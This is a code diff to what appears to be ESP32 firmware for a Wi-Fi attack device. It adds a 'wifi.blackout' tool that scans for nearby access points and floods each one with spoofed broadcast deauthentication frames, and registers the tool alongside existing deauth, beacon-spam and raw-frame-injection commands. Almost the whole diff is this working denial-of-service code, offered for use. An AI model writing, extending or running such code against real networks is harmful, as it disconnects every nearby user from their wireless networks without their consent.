@@ -477,6 +477,56 @@ static bool wifiBeaconSpamTool(const char* args, char* out, size_t cap) {
     return true;
 }
 
+// --- wifi.blackout: deauth every AP from a fresh scan (Field-Op) ---
+static bool wifiBlackoutTool(const char* args, char* out, size_t cap) {
+    int perAp = jsonInt(args, "count", 8);
+    if (perAp < 1) perAp = 1;
+    if (perAp > 32) perAp = 32;
+
+    // A blackout needs to know what is out there: run a fresh scan first.
+    if (WiFi.getMode() == WIFI_OFF || WiFi.getMode() == WIFI_AP) WiFi.mode(WIFI_STA);
+
+    int n = WiFi.scanNetworks(false, false, false, 300);
+    if (n < 0) n = 0;
+
+    // Deauth frame template (type 0x00, subtype 0x0C = deauthentication).
+    // Destination = broadcast; source/BSSID = the AP's BSSID; reason 0x0007.
+    uint8_t deauth[26];
+    memset(deauth, 0, sizeof(deauth));
+    deauth[0] = 0xC0;
+    deauth[1] = 0x00;
+    for (int i = 0; i < 6; i++) deauth[4 + i] = 0xFF;   // DA broadcast
+    deauth[24] = 0x07;
+    deauth[25] = 0x00;
+
+    int aps = 0, sent = 0;
+    for (int i = 0; i < n && aps < 64; i++) {
+        uint8_t bssid[6];
+        if (!WiFi.BSSID(i)) continue;
+        memcpy(bssid, WiFi.BSSID(i), 6);
+        int ch = WiFi.channel(i);
+        if (ch < 1 || ch > 13) ch = 1;
+
+        esp_wifi_set_promiscuous(false);
+        esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+
+        for (int j = 0; j < 6; j++) deauth[10 + j] = bssid[j];  // SA = AP
+        for (int j = 0; j < 6; j++) deauth[16 + j] = bssid[j];  // BSSID = AP
+        for (int j = 0; j < perAp; j++) {
+            deauth[22] = (j & 0x0F) << 4;
+            deauth[23] = 0x00;
+            esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, deauth, sizeof(deauth), false);
+            if (err == ESP_OK) sent++;
+            delay(12);
+        }
+        aps++;
+    }
+    WiFi.scanDelete();
+    snprintf(out, cap, "{\"ok\":true,\"aps\":%d,\"per_ap\":%d,\"sent\":%d}",
+             aps, perAp, sent);
+    return true;
+}
+
 // --- wifi.raw_tx: inject a raw 802.11 frame ---
 static bool wifiRawTxTool(const char* args, char* out, size_t cap) {
     char hex[512] = {};
@@ -1540,6 +1590,7 @@ void registerMonarchTools() {
 
     // WiFi — X / Field-Op
     MonarchCommandBus::registerTool("wifi.deauth",              MonarchCommandBus::Access::FieldOp, wifiDeauthTool);
+    MonarchCommandBus::registerTool("wifi.blackout",            MonarchCommandBus::Access::FieldOp, wifiBlackoutTool);
     MonarchCommandBus::registerTool("wifi.beacon_spam",         MonarchCommandBus::Access::FieldOp, wifiBeaconSpamTool);
     MonarchCommandBus::registerTool("wifi.raw_tx",              MonarchCommandBus::Access::FieldOp, wifiRawTxTool);
 
